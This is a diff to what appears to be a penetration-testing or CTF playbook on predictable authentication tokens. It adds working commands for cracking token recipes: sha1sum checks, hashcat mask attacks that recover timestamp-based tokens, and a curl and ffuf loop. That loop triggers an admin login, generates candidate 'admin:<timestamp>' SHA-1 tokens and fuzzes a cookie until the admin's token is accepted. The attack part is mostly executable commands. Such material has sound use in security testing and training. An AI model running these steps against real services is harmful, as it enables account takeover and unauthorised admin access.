@@ -15,6 +15,18 @@ It tries md5/sha1/sha256 of combos like `user`, `user:ts`, `ts`, `user+ts`, `res
 Common bad recipes: `hash(username)`, `hash(username + timestamp)`, `hash("reset:" + username)[:20]`,
 `uuid1()` (time-based), `random.seed(time)`, incrementing ints, `base64(user:time)`.
 
+**With standard tools**: test a recipe by hand, or let hashcat find the timestamp.
+```bash
+echo -n 'agent' | sha1sum;  echo -n "agent:$(date +%s)" | sha1sum      # does one match your token?
+echo '<observed_token>' > tok.txt
+hashcat -m 100  -a 3 tok.txt 'agent:?d?d?d?d?d?d?d?d?d?d'      # sha1("agent:<10-digit unix ts>")
+hashcat -m 0    -a 3 tok.txt 'agent?d?d?d?d?d?d?d?d?d?d'       # md5("agent<ts>")
+hashcat -m 1400 -a 3 tok.txt 'reset:agent'                     # sha256 of a fixed string (no ?d)
+```
+Modes by length: 32 hex = `-m 0` (MD5), 40 = `-m 100` (SHA-1), 64 = `-m 1400` (SHA-256).
+A hit shows you the exact recipe. **CyberChef** does the same by hand (MD5/SHA1/SHA2 operations).
+A token cut short (`[:20]`) can't go into hashcat: hash the candidate and compare the first chars.
+
 ## 2. Predict the victim's token
 ```bash
 # trigger the admin login (bot/refresh endpoint) and record your clock around it
@@ -23,6 +35,14 @@ python scripts/auth/ts_token_brute.py $T --trigger /bot/refresh-oncall \
 ```
 `--fmt` = `algo:template` with `{ts}` (unix seconds), `{ms}` (milliseconds) or `{user}`.
 Clock skew? widen `--window`. Token as header/param? `--header` / `--param`.
+
+**With standard tools** (curl + bash + ffuf):
+```bash
+now=$(date +%s); curl -s $T/bot/refresh-oncall >/dev/null            # trigger the admin login
+for ts in $(seq $((now-5)) $((now+5))); do echo -n "admin:$ts" | sha1sum | cut -d' ' -f1; done > cands.txt
+ffuf -u $T/ticket/admin -b 'token=FUZZ' -w cands.txt -mc 200          # the 200 line is the admin token
+```
+Header instead of cookie: `-H 'Authorization: Bearer FUZZ'`. Burp Intruder with `cands.txt` works too.
 
 ## 3. Randomness check
 Collect 50+ tokens (Burp Sequencer) — low entropy, sequential bytes or repeated prefixes ⇒ brute
